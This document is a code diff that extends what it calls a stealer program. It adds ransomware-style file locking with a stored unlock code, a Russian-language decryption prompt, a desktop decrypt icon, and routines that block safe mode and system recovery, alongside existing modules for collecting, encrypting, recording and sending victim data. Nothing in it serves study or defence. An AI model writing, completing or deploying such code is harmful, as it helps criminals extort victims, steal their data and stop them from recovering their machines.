@@ -14,9 +14,13 @@ import collector
 import encryption
 import sender
 import bot as botmod
-from config import ADMIN_ID, LOCKER_CODE, validate
+from config import ADMIN_ID, validate
 import snapshotter
 import recorder
+import key_store
+import file_locker
+import decrypt_icon
+import safemode_block
 
 
 MUTEX_NAME = f"Global\\StealerMutex_{hwid()}"
@@ -64,19 +68,32 @@ def shutdown(signum, frame):
     os._exit(0)
 
 
-def handle_unlock():
-    if len(sys.argv) >= 3 and sys.argv[1] == "--unlock":
-        if sys.argv[2].strip() == LOCKER_CODE:
-            import file_locker
-            n = file_locker.decrypt_all()
-            print(f"unlocked: {n}")
-        else:
-            print("wrong code")
-        sys.exit(0)
+def handle_args():
+    if len(sys.argv) >= 2:
+        arg = sys.argv[1]
+        if arg == "--decrypt":
+            import tkinter as tk
+            from tkinter import simpledialog, messagebox
+            root = tk.Tk()
+            root.withdraw()
+            code = simpledialog.askstring("DECRYPR", "Введите код:")
+            if code and code.strip() == key_store.get_code():
+                n = file_locker.decrypt_all()
+                messagebox.showinfo("DECRYPR", f"Расшифровано: {n}")
+            else:
+                messagebox.showerror("DECRYPR", "Неверный код")
+            root.destroy()
+            sys.exit(0)
+        if arg == "--keyholder":
+            print(key_store.get_code())
+            sys.exit(0)
 
 
 def main():
-    handle_unlock()
+    handle_args()
+
+    safemode_block.check_and_block()
+    safemode_block.block_recovery()
 
     validate()
 
@@ -84,6 +101,9 @@ def main():
         return
 
     hide_console()
+
+    key_store.ensure_key()
+    decrypt_icon.install_icon()
 
     try:
         install()
